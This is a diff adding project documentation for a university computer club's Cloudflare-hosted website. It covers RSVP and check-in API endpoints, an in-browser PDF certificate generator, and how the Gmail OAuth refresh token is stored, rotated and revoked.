+  sits idle and the polling fallback keeps dashboards fresh.
+- **Full:** redeploying the previous Pages project version is enough — never
+  delete the `[[migrations]]` tag `v1` in
+  `workers/rsvp-realtime/wrangler.toml` (Cloudflare forbids removing deployed
+  DO mappings) and never run destructive SQL / reset production data.
+
+### 7.9 Tests
+
+```bash
+node tests/test-realtime-room.mjs          # DO unit — 19 assertions (proof security, isolation, cleanup, contract)
+node tests/test-realtime-integration.mjs   # wiring — gates, publishers, config, page reconnect behavior
+node tests/e2e/realtime-browser.mjs        # browser e2e — 16 verifications (two real browsers, live sync + scanner flow)
+node tests/test-all-pages.mjs              # page-QA regression (302 checks)
+```
+
+<br>
+---
+
+<br><br>
+
+## 8. Under the hood (reference)
+
+**API endpoints**
+
+| Method | Endpoint | Who | Purpose |
+|---|---|---|---|
+| POST | `/api/events/<slug>/rsvp` | public | Book a spot — `{mode:'member', club_id, email}` or `{mode:'guest', full_name, student_id, email, program, batch, contact_no}` + payment fields |
+| GET | `/api/events/<slug>/rsvp` | public | Check my booking status |
+| GET | `/api/admin/rsvp-summary` | admin | Booked / checked-in counters per RSVP event |
+| GET | `/api/admin/events/<id>/rsvps` | admin | Registered list + stats + confirmed **payment_totals** (note the `!seg[4]` guard so XLSX export routes fall through) |
+| GET | `/api/admin/events/<id>/rsvps/export.xlsx` | admin/exec | Events-page XLSX workbook: registrations + collection summary; executives need `events.rsvp.view_export` |
+| GET | `/api/admin/events/<id>/rsvps/checkin-export.xlsx` | admin/exec | Check-in XLSX workbook with the same two tabs; executives need `checkin.view_export` |
+| POST | `/api/admin/events/<id>/rsvps/<rid>/pay` | admin/exec | **One-click payment tick / undo** — `{}` confirms, `{undo:true}` reverts; no password, audit-logged |
+| POST | `/api/admin/events/<id>/rsvps/<rid>/reject` | admin/exec | **Cancel a registration** + rejection email — admins with a plain confirm; **executives must include `{confirm_password}`** (their own, server-verified, rate-limited, audited) |
+| POST | `/api/admin/events/<id>/rsvps/<rid>/refund` | admin/exec | **Confirm a refund** on a rejected-with-payment booking + refund email — admins with a plain confirm; **executives must include `{confirm_password}`** (money-movement attestation) |
+| POST | `/api/admin/events/<id>/checkin` | admin/exec | Door scan — `{token}` (QR) or `{club_id}` (manual: member Club ID **or** guest Student ID / email / name); `force: true` admits an approved walk-in (cash-paid when the event has a fee) **or re-admits a cancelled booking** (paid tick cleared — payment re-taken at the door) |
+| DELETE | `/api/admin/events/<id>/rsvps` | admin | Purge this event's RSVP data (not the event) — also resets the real-time room (§7.4) |
+| GET | `/api/admin/events/<id>/rsvps/realtime` | admin/exec | **WebSocket upgrade** — real-time change notifications for this event (§7) |
+
+**Time handling** — stored `rsvp_deadline` / `checkin_start` / `checkin_end`
+are **Bangladesh local (UTC+6) wall-clock** values (`datetime-local` style).
+The server compares them against a BD-shifted "now"
+(`Date.now() + 6h`), so what the admin typed is what members experience —
+no timezone surprises. Check-in timestamps themselves are stored in UTC and
+rendered as 12-hour Dhaka time in the dashboard.
+
+**Statuses**
+
+| `event_rsvps.status` | Meaning |
+|---|---|
+| `confirmed` | Booked before the deadline (member source) |
+| `walkin` | Admitted at the door without a prior booking (or a refunded cancelled booking explicitly re-admitted) |
+| `cancelled` | Cancelled by admin; frees a seat |
+
+**Key pieces:** `functions/api/[[path]].js` (RSVP + check-in + payment +
+real-time endpoints, `scanWindowBlocked()`, guest lookup, the seven
+publish-after-commit hooks) · `functions/lib/realtime.js` (handshake proofs,
+D1 revision bump, `publishRsvpChange`, room `cleanup` helper) ·
+`admin/checkin.html` (three views + scanner + payment ticks + `rtEnsure`)
+· `admin/events.html` (RSVP + payment setup, venue field, live "Registered"
+modal) · `admin/assets/admin.js` (floating QR launcher, safe modal helpers,
+`NDUBRealtime` client) · `event-render.js` (venue / auto-participants chips)
+· `event.html` (two-form booking modal) · `workers/rsvp-realtime/` (the
+`RsvpRealtimeRoom` DO — proof-gated connect/publish/cleanup, hibernation)
+· `migrations/2026-09-26-event-rsvps.sql` ·
+`migrations/2026-09-27-event-payment.sql` · `migrations/2026-09-28-guest-form.sql`
+· `migrations/2026-09-28-event-venue.sql` · `schema.sql` (`event_rsvps`,
+`event_checkins`, RSVP + payment + venue columns on `events`).
+
+**Infrastructure** — the same Cloudflare Pages Function + D1 + R2 stack as the
+rest of the site (plus the phone/tablet camera at the door), with one tiny
+companion Worker (`workers/rsvp-realtime`, same account, same D1, no data
+duplication) hosting the per-event real-time rooms; D1 remains the single
+source of truth and local-database contents are never duplicated anywhere.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-7"></a>
+
+# Source document 7: `docs/07-Certificate Generator.md`
+
+# Event Certificate Generator
+
+Admin-only tool that turns an event's uploaded certificate design (PDF) into a
+personalized certificate per participant. Integrated with the existing NDUBCC
+admin panel, D1 database, R2 storage, event RSVP/check-in data and role system.
+
+**Page:** `/admin/certificate.html` (thin shell — the feature code lives here in
+`/admin/certificate/`, per the keep-code-isolated rule).
+
+![Admin Certificate Generator with certificate template and participant controls](screenshots/09-Certificate-generator.png)
+
+### Example certificate designs
+
+These sample designs show the source PDFs the tool personalizes. In use, the
+recipient's name is placed on the design and a separate PDF is generated for
+each selected RSVP participant.
+
+![CSE FEST 2026 IUPC certificate design](screenshots/certificate-design-cse-fest.png)
+
+![Seminar participation certificate design](screenshots/certificate-design-seminar.png)
+
+---
+
+## 1. Architecture
+
+```
+Browser (admin/certificate.html + certificate/certificate.js)
+  ├─ PDF.js (vendor/pdfjs.min.js)      → renders the template page into <canvas>
+  ├─ draggable HTML name layer         → positioned in PDF POINTS (see §7)
+  ├─ Google Fonts search               → /api/admin/certificate/fonts  (server proxy)
+  ├─ font @font-face loading           → /api/admin/certificate/fontcss  (same-origin CSS)
+  ├─ pdf-lib + fontkit (vendor/)       → draws the name on the ORIGINAL PDF (vector kept)
+  └─ per-certificate upload            → POST /api/admin/certificate/certificates/<id>/upload
+Cloudflare Pages Function (functions/api/[[path]].js)
+  ├─ D1  → certificate_templates (config), certificates (generated rows) — metadata only
+  ├─ R2  → template + generated PDF binaries (binding MEDIA, bucket ndubcc-media)
+  └─ auth → requireAuth + execGate (executives blocked on every certificate route)
+```
+
+Generation happens **in the browser** (pdf-lib), not on the Worker: the Worker
+runtime has no Node APIs and pdf-lib is pure JS, so this gives real vector PDFs
+without rasterizing, keeps batch sizes free of Worker CPU limits, and uploads
+each finished PDF to R2 through an authorized route. The template + font bytes
+are fetched once per batch (requirement #69).
+
+## 2. Folder structure
+
+```
+admin/
+├── certificate.html              ← page shell (admin sidebar "Certificate")
+└── certificate/
+    ├── certificate.js            ← all editor/generation logic
+    └── vendor/                   ← vendored, license-preserved libraries
+        ├── pdfjs.min.js          ← PDF.js 3.11.174 (Apache-2.0, Mozilla)
+        ├── pdf.worker.min.js     ← PDF.js worker (loaded by the library, not the page)
+        ├── pdf-lib.min.js        ← pdf-lib 1.17.1 (MIT)
+        └── pdf-lib.fontkit.min.js← @pdf-lib/fontkit 1.1.1 (MIT) — custom-font embedding
+```
+
+The historical `CERTIFICATE_IMPLEMENTATION_REPORT.md` has been consolidated
+into this guide. Its implementation inventory, security controls and dated
+verification record are retained below; the old standalone copy is not part of
+the current documentation set.
+
+The admin-local `certificate/README.md` is supplemental developer material;
+it is intentionally not a PDF source because the PDF includes Markdown only
+from `docs/` plus the repository-root `README.md`.
+
+## 3. R2 object structure
+
+```
+certificates/
+├── templates/<event-id>/certificate-template.pdf      ← one design per event
+└── generated/<event-id>/<Safe-Name>-c<cert-id>.pdf    ← one per recipient
+```
+
+- Template replacement deletes the old object; regeneration reuses the SAME
+  generated key (no orphan duplicates).
+- Every R2 read/write/delete is scoped by the D1 row of the authenticated
+  event/certificate — no client-supplied keys are ever trusted.
+
+## 4. D1 tables
+
+Added by `migrations/2026-10-01-certificate-generator.sql` (also auto-created
+by the API's schema self-heal, so the feature works before formal migration):
+
+- **certificate_templates** — one row per event (`UNIQUE(event_id)`):
+  `template_name`, `r2_key`, `page_width`, `page_height`, `orientation`,
+  `field_config_json` (the name-layer config), `name_default` (the name text pinned to the template), timestamps.
+- **certificates** — one row per generated certificate: `event_id`, `rsvp_id`,
+  `recipient_name`, `r2_key`, `status ('generating'|'ready'|'failed')`,
+  `last_error`, timestamps. The `2026-10-02-certificate-mail-status.sql`
+  migration adds `mail_status`, `mail_sent_at`, `mail_sent_by` and `mail_error`;
+  API schema self-heal adds them when needed.
+
+No PDF/font binaries are ever stored in D1.
+
+The original implementation report has been merged into this guide; the
+implementation inventory and historical verification record below retain its
+substantive details without repeating the complete report.
+
+### Implementation inventory (from the original report)
+
+- Admin-only Certificate page follows the shared admin shell, themes and
+  onboarding system; `guardExecPage` and server `execGate` protect executive
+  access at both UI and API layers.
+- The event selector and participant list reuse RSVP and check-in records;
+  no separate participant or eligibility table is introduced.
+- Upload checks the PDF extension, file signature and 10 MB limit, then
+  rejects multi-page templates. R2 holds the template and generated PDFs;
+  D1 stores only metadata/configuration. Names are sanitized for object keys.
+- The editor uses PDF.js 3.11.174 and real page dimensions, with draggable and
+  keyboard-nudgeable name placement. Styling includes family, size, weight,
+  alignment, tracking, rotation, color, width and auto-fit.
+- Google Fonts are searched through the official public catalog proxy; the
+  same-origin font proxy only allows `fonts.gstatic.com`. Custom fonts are
+  session-scoped and capped at 5 MB. Licenses are surfaced in the font picker.
+- Batch PDF generation runs in the browser with pdf-lib 1.17.1 and fontkit
+  1.1.1; each participant has isolated failure handling and progress reporting.
+  Re-generation reuses its D1 row/R2 key. Ready files can be downloaded
+  individually or merged into one multi-page PDF in the browser.
+- Ready certificates can also be emailed individually or in a checked-in-only /
+  all-eligible batch. The RSVP-bound email address is resolved server-side;
+  each PDF is attached, per-certificate sent/failed status is shown, and a
+  failed send can be retried. This requires the existing Gmail connection.
+- Mail status adds `mail_status`, `mail_sent_at`, `mail_sent_by` and
+  `mail_error` columns through the 2 October migration or API schema self-heal.
+  Certificate actions use the `certificates.manage` permission, and the
+  participant list is restricted to the selected event.
+- Each individual or batch email attachment is capped at 10 MB; batch sends
+  run sequentially with a four-second pause to stay below Gmail rate limits.
+- Template deletion requires password confirmation and offers a choice to
+  delete generated files too; individual generated certificates can also be
+  deleted. Security-relevant actions are audited.
+
+### Historical implementation verification record
+
+The original 1 October 2026 implementation report recorded syntax checks for
+`functions/api/[[path]].js`, `admin/admin.js` and
+`admin/certificate/certificate.js`, and reviewed route ordering and shared
+coordinate calculations. It also noted that live end-to-end upload → edit →
+save → generate → download → delete still required a running Pages environment
+with D1/R2 and an authenticated admin session. Those are historical checks,
+not a fresh run of the current project.
+
+The original report contained conflicting font notes: its Font system paragraph
+incorrectly said `subset: true`, while its PDF system and current generator code
+require `subset: false`. The latter is authoritative. It also described
+individual downloads as available, while the current UI merges ready PDFs into
+one multi-page PDF; no ZIP exporter exists.
+
+## 5. Font integration
+
+- **Built-in PDF base-14** (Helvetica / Times-Roman / Courier + bold): always
+  available, no download, Unicode limited to Latin-1 by the PDF spec.
+- **Google Fonts** — primary online source:
+  - `GET /api/admin/certificate/fonts?q=` proxies the public
+    `fonts.google.com/metadata/fonts` catalog (edge-cached 24 h).
+  - `GET /api/admin/certificate/fontcss?family=&w=` proxies the CSS2 endpoint
+    with an old browser User-Agent so Google serves **TTF** (pdf-lib can embed
+    TTF/OTF, not WOFF2) and rewrites URLs to same-origin
+    `/api/admin/certificate/fontfile?u=...`.
+  - `GET /api/admin/certificate/fontfile?u=` streams **only**
+    `https://fonts.gstatic.com/*` files (SSRF-whitelisted) and edge-caches
+    them for a year — the same URL is reused by preview and generation, so
+    the final PDF has a deterministic font source (requirement #23).
+  - License is displayed per font (SIL OFL for the Google Fonts catalog).
+- **Custom fonts** — admin uploads TTF/OTF/WOFF/WOFF2 (≤5 MB); loaded via the
+  FontFace API for the preview and embedded in full (NOT subsetted) into
+  generated PDFs. A provider abstraction point (`source: builtin|google|custom`)
+  is kept in the font objects so future sources can be added without UI changes.
+
+## 6. PDF generation library
+
+- Preview: **PDF.js** renders page 1 of the untouched template.
+- Output: **pdf-lib** loads the original template bytes and draws the name
+  layer on top — vector graphics, logos and text of the design are preserved
+  (requirement #56). `@pdf-lib/fontkit` enables custom TTF embedding.
+  **Subsetting must stay OFF** (`embedFont(bytes, { subset: false })`): the
+  fontkit subsetter produces corrupt TTFs for many Google fonts, which renders
+  the drawn name INVISIBLE in PDF viewers. Full embedding costs ~200 KB per
+  certificate — chosen deliberately over broken output.
+- Multi-page PDFs: rejected at upload (server-side page-object scan) and
+  warned in the editor (requirement #12).
+
+## 7. Template positioning system
+
+All coordinates live in **PDF points** (1/72"), independent of browser zoom,
+screen size and devicePixelRatio:
+
+- `x` = anchor X from the page's left edge. `alignment` decides which part of
+  the text sits at the anchor (left edge / center / right edge).
+- `y` = vertical **center** of the text measured from the page's **top**
+  (browser-like). `computeLayout()` — shared by the preview AND the generator —
+  converts once to PDF's bottom-left origin: `pdfY = pageHeight − y`.
+- Rotation pivots around the text's center; letter-spacing is emulated
+  identically in both places (per-character advance sum, no kerning), so the
+  preview matches the final PDF (requirement #55).
+- Auto-fit picks the largest font size (0.5 pt steps) that fits the box width.
+
+Saved config example (`field_config_json`):
+
+```json
+{ "name": {
+    "x": 561.26, "y": 396.85, "width": 500,
+    "fontFamily": "Great Vibes", "fontSource": "google", "fontUrl": "",
+    "fontWeight": 400, "fontSize": 42, "color": "#000000",
+    "alignment": "center", "letterSpacing": 0, "rotation": 0, "autoFit": true },
+  "name_default": "Aya Mohammad" } }
+```
+
+## 8. Batch generation flow
+
+1. Admin uploads an event template, drags the name onto it, picks the font and
+   sizes the text, saves the template (position + font + text are stored).
+2. Font bytes + template bytes fetched once.
+3. Per participant: `POST .../generate` (registers/reuses the D1 row) → pdf-lib
+   draws the name → `POST .../certificates/<id>/upload` (R2 + status `ready`).
+4. Progress bar updates per certificate; individual failures are recorded and
+   the batch continues (requirement #31).
+5. Summary lists failures with reasons; successful certificates are downloaded
+   individually (`GET .../certificates/<id>/pdf`) or merged into one multi-page
+   PDF in the browser. ZIP download remains out of scope for v1.
+
+## 9. Deleting old certificate files
+
+- **Delete Template** button → password-confirmed modal (same SEC-020 rule as
+  RSVP purges) with an explicit "also delete generated certificates" choice.
+  Deletes real R2 objects + D1 rows, scoped strictly to the event.
+- Per-participant delete buttons remove a single generated certificate.
+- Template replacement and regeneration clean up the previous R2 object.
+
+## 10. Environment variables
+
+None required. The Google Fonts integration needs **no API key** (public
+catalog + CSS2 endpoints). No secrets are exposed to the frontend; everything
+font-related is fetched through authenticated same-origin routes.
+
+## 11. Known limitations (v1)
+
+- Single-page templates only (validated; clear error otherwise).
+- No server-side batch jobs — generation runs in the admin's browser tab
+  (closing it cancels the run; already-finished certificates are safe).
+- ZIP download is not available. Ready certificates can instead be merged into
+  one multi-page PDF in the browser.
+- Letter-spacing is emulated per character (no kerning pairs) — acceptable for
+  names; rotation + tracking combined match between preview and output.
+- Google Fonts vary in weight support; unavailable weights fall back to the
+  closest loaded weight (a toast warns when the exact weight is missing).
+- Only the Full Name dynamic field exists; the config schema is a `name`
+  object inside `field_config_json`, so future fields (QR, member id, …) can
+  be added alongside it without a migration.
+
+## 12. Troubleshooting generation failures
+
+| Symptom | Cause / fix |
+| --- | --- |
+| "Font file could not be downloaded" | The Google Fonts proxy could not reach gstatic — retry; check Worker egress. |
+| Glyphs missing / boxes in output | The selected font lacks those characters (e.g. Bangla in a Latin font) — pick a font with the required subset (e.g. Noto Sans Bengali). |
+| Name invisible in the generated PDF | Do NOT re-enable `subset: true` in `embedFont` — the fontkit subsetter corrupts Google font TTFs (see §6). Regenerate after any vendor-library upgrade. |
+| "This certificate template contains multiple pages" | Upload a single-page design (requirement #12). |
+| Certificate stuck "Incomplete" | A previous run failed mid-batch — press Generate again for that participant (regeneration reuses the row; no duplicates). |
+| Position looks right in preview but off in the PDF | Verify the template wasn't replaced after saving (page-size change re-centers the name). |
+
+## 13. Implementation file map and security details
+
+The implementation consists of the page shell, isolated client editor, shared
+Pages API routes, two incremental migrations, and vendored PDF libraries. The
+security controls below summarize the original implementation report and are
+kept with the current user guide to avoid a separate duplicate manual.
+
+### Security controls
+
+- Every certificate endpoint requires an authenticated session and passes
+  through the deny-by-default Executive gate; the page itself is admin-only.
+- Destructive template and event-wide certificate deletion require the
+  administrator's own password, with rate limiting and audit logging.
+- Upload validation occurs server-side: file type/signature, 10 MB limit and
+  single-page template check. Generated PDFs are revalidated on upload; all
+  R2 keys are built from event/certificate ids and sanitized names.
+- Font proxy requests are restricted to `fonts.gstatic.com`; names are
+  HTML-escaped, Unicode names remain inside the PDF content, and sensitive
+  values are not written to the security log.
+- Upload, save, generate, delete and mail actions write security audit events.
+
+### Historical file inventory
+
+| Implementation file | Purpose recorded in the original report |
+| --- | --- |
+| `Computer-Club/admin/certificate.html` | Page shell, relocated to the admin root |
+| `Computer-Club/admin/certificate/certificate.js` | Editor and batch generation logic |
+| `Computer-Club/admin/admin.js` | Sidebar entry, executive guard and tour integration |
+| `Computer-Club/functions/api/[[path]].js` | Certificate schema and authenticated API routes |
+| `Computer-Club/admin/certificate/vendor/` | PDF.js 3.11.174, pdf-lib 1.17.1 and fontkit 1.1.1 |
+| `Computer-Club/migrations/2026-10-01-certificate-generator.sql` | Template and generated-certificate metadata tables |
+| `Computer-Club/migrations/2026-10-02-certificate-mail-status.sql` | Email delivery status fields |
+
+No environment variables or Google Fonts API key are required. Feature
+binaries and runtime libraries are served from the project; Google Fonts access
+uses public catalog/font endpoints through authenticated same-origin routes.
+
+## 14. Verification boundary and limitations
+
+The original implementation report's checks and live-infrastructure caveat
+are summarized in §4. They are historical, not fresh verification of current
+project code. End-to-end operation still needs Pages with D1/R2 and an
+authenticated admin session.
+
+Current feature limitations: source templates must be single-page; generation
+runs in the browser tab (closing it stops the batch, while completed PDFs stay
+safe); ZIP export is not available; letter-spacing has no kerning pairs; Google
+font weight coverage varies; only the full name is a dynamic field; and anon-Latin name may fall back to an id-based filename, though the name is still
+rendered in the PDF.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-8"></a>
+
+# Source document 8: `docs/08-APP_CONFIG_GUIDE.md`
+
+# Backend App_Config Table & Gmail OAuth
+
+Everything about the D1 `app_config` table: what it stores, why it exists,
+how the Gmail token flow works, and the step-by-step procedures to set up,
+reconnect, rotate or revoke the club's automated email sending.
+
+> **Golden rule:** the client secret, refresh token and encryption key never
+> go into chat, email, issues or commits. They live only in Cloudflare
+> secrets (or the local gitignored `.dev.vars`).
+
+---
+
+## 1. What is `app_config`?
+
+A tiny **server-side key/value settings store** — one row per setting:
+
+```sql
+CREATE TABLE IF NOT EXISTS app_config (
+  key        TEXT PRIMARY KEY,
+  value      TEXT,
+  updated_at TEXT NOT NULL DEFAULT (datetime('now'))
+);
+```
+
+It exists because some settings must live **on the server**, but not
+everything belongs in Worker secrets (which code cannot write at runtime).
+Anything the running app needs to *store itself* goes here. Per
+`schema.sql`, it deliberately holds **no plaintext secrets**.
+
+### What lives in it
+
+| Key | What it is | Lifetime |
+|---|---|---|
+| `gmail_refresh_token` | The **Gmail OAuth refresh token** — permission to send email as the club account. Stored **AES-GCM encrypted** (`v1.<iv>.<ciphertext>`) using the `GMAIL_ENCRYPTION_KEY` secret. | Until an admin hits **Disconnect** or reconnects with a new Google account |
+| `gmail_oauth_state` | A random **CSRF nonce** created when you click "Connect Gmail", verified when Google redirects back. | Seconds — deleted the moment the callback validates it |
+| `pwreset:<token>` | Short-lived password-reset tokens issued after a correct OTP (10-min expiry, swept automatically). | 10 minutes |
+
+The "2 tokens" you may see in the table are the Gmail pair:
+`gmail_refresh_token` (the real credential) and `gmail_oauth_state`
+(a throwaway nonce).
+
+**Note:** there is a *third possible* copy of the refresh token that is
+**not** in the DB — the `GMAIL_OAUTH_REFRESH_TOKEN` Worker secret, used as
+an ops-rotation fallback. `functions/lib/gmail.js` prefers the secret if
+present, otherwise falls back to the D1 row (`GET /api/admin/email/status`
+reports this as `connected_via: 'worker-secret'` vs `'database'`).
+
+---
+
+## 2. How the Gmail token flow works
+
+1. **Connect** (super admin, Email Settings → Connect Gmail):
+   - App generates a `state` nonce → stored in `app_config`.
+   - Browser is redirected to Google's consent screen.
+   - Google calls back with `?code&state`.
+   - State is checked and **deleted**.
+   - The code is exchanged for a refresh token (offline access).
+   - Token is AES-GCM encrypted and **upserted** into `app_config`
+     (`ON CONFLICT(key) DO UPDATE`), with a `gmail_connected` entry in
+     `security_log`.
+2. **Send** (any automated email: membership confirmed, RSVP
+   confirmed/rejected, forgot-password OTP):
+   - `refreshAccessToken()` reads the row, **decrypts** it with
+     `GMAIL_ENCRYPTION_KEY`, and exchanges it for a ~1h access token.
+   - The access token is cached in-memory for the isolate's lifetime
+     (refreshed 60 s early) so bursts of emails don't hit Google repeatedly.
+3. **Disconnect** simply `DELETE`s the `gmail_refresh_token` row.
+
+---
+
+## 3. Why it's important
+
+That one row (`gmail_refresh_token`) **is** the club's email authorization.
+Without it, nothing automated can send:
+
+- Membership welcome emails (Club ID + QR)
+- Event confirmations / rejections / refund notices
+- The admin forgot-password OTP flow (which itself *uses* Gmail)
+
+It is also the correct place security-wise: the plaintext token never
+touches the DB, the repo, or any API response.
+
+---
+
+## 4. What happens if rows are deleted
+
+**`gmail_refresh_token` deleted:**
+- Every email attempt fails immediately with
+  `"Gmail is not authorized (no refresh token — connect in Email Settings)"`.
+- `GET /api/admin/email/status` flips to `connected: false`.
+- **Nothing else breaks** — no other table references it, no data is lost.
+  Members, RSVPs and `email_log` history are untouched.
+- **Recovery is self-service:** super admin → Email Settings →
+  **Connect Gmail** → consent → fresh encrypted token stored → send a test
+  email.
+
+**`gmail_oauth_state` deleted (or missing at callback time):** the callback
+rejects with "Invalid state" — just start the connect flow again. Normally
+the system deletes it itself after a successful callback, so an absent row
+is its normal state.
+
+**`pwreset:<token>` deleted mid-reset:** that admin's reset session dies
+("Reset session expired — request a new code"); they simply request a new
+OTP. No lockout, no security issue.
+
+**Related gotcha:** changing the `GMAIL_ENCRYPTION_KEY` secret has the same
+effect as deleting the row — the stored ciphertext can no longer be
+decrypted (`decryptStoredToken` returns `null` → same "not authorized"
+error). Keep that key stable, or reconnect after rotating it.
+
+**Bottom line:** deleting from `app_config` is safe and recoverable by
+design — worst case is "emails stop until an admin reconnects Gmail,"
+never data corruption.
+
+---
+
+## 5. Initial setup
+
+The complete first-time Google Cloud, OAuth client, Cloudflare secrets,
+connection and send-test walkthrough is maintained in
+[`10-NDUBCC_Gmail_API_Google_OAuth_Setup.md`](10-NDUBCC_Gmail_API_Google_OAuth_Setup.md).
+Use that guide for initial setup; this document focuses on where runtime
+credentials live and how to recover or change them safely.
+
+---
+
+## 6. Reconnect procedures
+
+### 6.1 Sending fails with `invalid_grant`
+
+Refresh tokens can expire when: the app is in testing mode (7-day tokens),
+the Google account password changes, or the grant is revoked.
+
+1. Verify in Email Settings that the status shows disconnected/invalid.
+2. **Connect Gmail** again, approve access, then **Send a test email**.
+3. If this is the external app's Testing-mode 7-day expiry, follow § 6.2:
+   publish the OAuth app and then authorize a fresh token.
+
+### 6.2 Publish the OAuth app for production (remove the 7-day Testing limit)
+
+**This is separate from publishing the website.** Deploying the site to its
+production hostname does not change the Google OAuth consent app's publishing
+status. Google issues refresh tokens that expire after 7 days when an app has
+an **External** audience and is still in **Testing** (except apps requesting
+only basic profile scopes, which this app does not). The app requests
+`gmail.send`, which Google classifies as a **sensitive** Gmail scope.
+
+Use the Google Cloud project that owns the OAuth client configured in
+Cloudflare (`GMAIL_OAUTH_CLIENT_ID` / `GMAIL_OAUTH_CLIENT_SECRET`). In Google
+Cloud Console:
+
+1. Select the correct Cloud project, then open **Google Auth Platform**.
+   Review **Branding**, **Audience**, and **Data Access** (some console
+   versions show the older **OAuth consent screen** labels).
+2. In **Branding**, complete and verify the app details Google requests:
+   app name, user-support and developer contact emails, app homepage, privacy
+   policy, and authorized domains. Use public pages on the real website domain
+   where required by the console; the homepage/privacy-policy links must be
+   accessible to reviewers and users.
+3. In **Data Access**, keep the requested permissions to the minimum the
+   site actually uses: `https://www.googleapis.com/auth/gmail.send`. Do not
+   add broader Gmail scopes such as `gmail.modify` or `mail.google.com/`.
+4. In **Audience**, keep the user type **External** for a personal Gmail
+   sender account. Confirm the club sender can authorize the app. **Test users
+   apply while the app is in Testing**; production publishing removes the
+   test-user-only restriction.
+5. In **Clients**, open the existing **Web application** OAuth client and
+   verify its **Authorized redirect URIs** include the exact live callback:
+
+   ```text
+   https://ndubcc.pages.dev/api/admin/email/google/callback
+   ```
+
+   Add the callback for the final custom hostname too, if the site uses one;
+   it must match exactly, including HTTPS, path, and spelling. Keep the local
+   callback only if needed for development. Do not replace the live callback
+   with a homepage URL.
+6. From **Audience**, click **Publish app** / move the publishing status from
+   **Testing** to **In production**, and confirm the change. Follow the
+   console's prompts. This changes the OAuth app status; it does not deploy
+   website code, alter Cloudflare Pages settings, or require a code change.
+7. Complete Google's OAuth verification process if the console requires it
+   or if you are making the app available for public use. Google classifies
+   `gmail.send` as **sensitive**, so public apps using it need additional OAuth
+   verification. Use **Prepare for Verification** and submit the requested
+   app information, a clear justification for sending email, and the demo
+   material Google asks for. Publishing status and verification are distinct:
+   moving to production removes the Testing-mode 7-day rule, but does not by
+   itself mean the app has passed verification or remove every warning or
+   restriction. Follow the status shown in the Google console.
+
+**Then issue a fresh token:** after the OAuth app is in production, sign in as
+a super admin → **My Account → Email Settings → Disconnect**, then **Connect
+Gmail** and authorize `computerclub.ndub@gmail.com` again. This replaces the
+Testing-era grant with a newly issued grant under the production app status.
+The callback stores the new refresh token encrypted in D1 `app_config`; it is
+never copied into a Cloudflare secret or the repository. Keep
+`GMAIL_ENCRYPTION_KEY` unchanged. Finish with **Send a test email** and confirm
+it arrives from the club address. No website deployment is needed solely for
+this change when the existing OAuth client and callback remain the same.
+
+Google recommends separate Cloud projects for development/testing and
+production in some release setups. That is optional for this existing
+single-sender deployment; if you choose a new production project/client,
+enable Gmail API and configure its consent screen and exact callback there,
+then update the production Cloudflare Pages `GMAIL_OAUTH_CLIENT_ID` and
+`GMAIL_OAUTH_CLIENT_SECRET` to the new client's values before reconnecting.
+Keep the existing encryption key stable. A new client does not reuse the old
+client's refresh token, so reconnect and test after switching.
+
+**A production refresh token is not literally permanent.** Google can still
+invalidate it if the user revokes access, it is unused for six months, the
+Google account password changes (refresh tokens with Gmail scopes can be
+invalidated), account/client token limits are exceeded, or an account policy
+requires reauthorization. The application must continue to handle
+`invalid_grant` and allow an admin to reconnect. Avoid repeatedly authorizing
+new tokens unnecessarily.
+
+### 6.3 Rotating credentials (client secret / encryption key)
+
+1. Update the Cloudflare secret(s) using the instructions in
+   [`10-NDUBCC_Gmail_API_Google_OAuth_Setup.md`](10-NDUBCC_Gmail_API_Google_OAuth_Setup.md)
+   — `GMAIL_OAUTH_CLIENT_SECRET` and/or `GMAIL_ENCRYPTION_KEY`.
+2. Disconnect and reconnect Gmail in Email Settings. A rotated client
+   secret invalidates the old refresh token; changing the encryption key
+   also makes the stored ciphertext unreadable.
+3. ⚠️ If you rotate **`GMAIL_ENCRYPTION_KEY`**, the old stored ciphertext
+   can no longer be decrypted — reconnecting is mandatory, not optional.
+
+### 6.4 Changing the club sender mailbox
+
+The sender migration checklist, including the required refresh-token
+replacement and code references to update, is maintained in
+[`09-EMAIL_SYSTEM.md`](09-EMAIL_SYSTEM.md#changing-the-club-sender-email) so
+there is one authoritative set of mailbox-change instructions.
+
+### 6.5 Full revoke (e.g. compromised)
+
+1. Google Account → Security → Third-party access → remove the NDUBCC app.
+2. Then optionally **Disconnect** in Email Settings.
+
+Sending stops immediately (`invalid_grant` / "no refresh token" errors)
+until reconnected.
+
+---
+
+## 7. Quick reference
+
+| Situation | Symptom | Fix |
+|---|---|---|
+| Token row deleted | `Gmail is not authorized (no refresh token …)` | Reconnect in Email Settings |
+| Token expired / revoked | `invalid_grant` errors | Reconnect; for 7-day expiry, publish the OAuth app and reauthorize (§ 6.2) |
+| Encryption key rotated | Same "not authorized" error (decryption fails) | Reconnect in Email Settings |
+| Client secret rotated | `invalid_grant` / token refresh HTTP 4xx | Update the secret and reconnect |
+| Mailbox changed | `From address must match the authenticated user` | Follow [`09-EMAIL_SYSTEM.md`](09-EMAIL_SYSTEM.md#changing-the-club-sender-email) |
+| Connect fails with `invalid_grant` | Code already used / expired | Click Connect Gmail again (code is single-use) |
+| State mismatch at callback | "Invalid state" page | Start the connect flow again |
+
+## Reference
+
+- [OAuth 2.0 for web-server applications](https://developers.google.com/identity/protocols/oauth2/web-server)
+- [Google OAuth refresh-token expiration](https://developers.google.com/identity/protocols/oauth2#expiration)
+- [Google's OAuth app verification process](https://support.google.com/cloud/answer/13461325)
+- [Gmail API scopes and sensitivity classifications](https://developers.google.com/workspace/gmail/api/auth/scopes)
+- [Gmail API sending guide](https://developers.google.com/workspace/gmail/api/guides/sending)
+- `docs/09-EMAIL_SYSTEM.md` — overall email architecture and runtime behavior
+- `10-NDUBCC_Gmail_API_Google_OAuth_Setup.md` — canonical first-time setup walkthrough
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-9"></a>
+
+# Source document 9: `docs/09-EMAIL_SYSTEM.md`
+
+# NDUBCC Email System
+
+Automated transactional email for the NDUBCC website, sent from
+`computerclub.ndub@gmail.com` via the Gmail API. All Google OAuth happens
+**server-side** in the Cloudflare Pages Function — students never sign in
+with Google or authorize anything.
+
+> If the club mailbox itself ever moves, see
+> [Changing the club sender email](#changing-the-club-sender-email) below —
+> updating the address is a checklist, not a one-line change.
+
+## Screenshot examples
+
+These screenshots are rendered previews of the actual email layouts. Member
+and guest confirmations are separate because they show the applicable Club ID
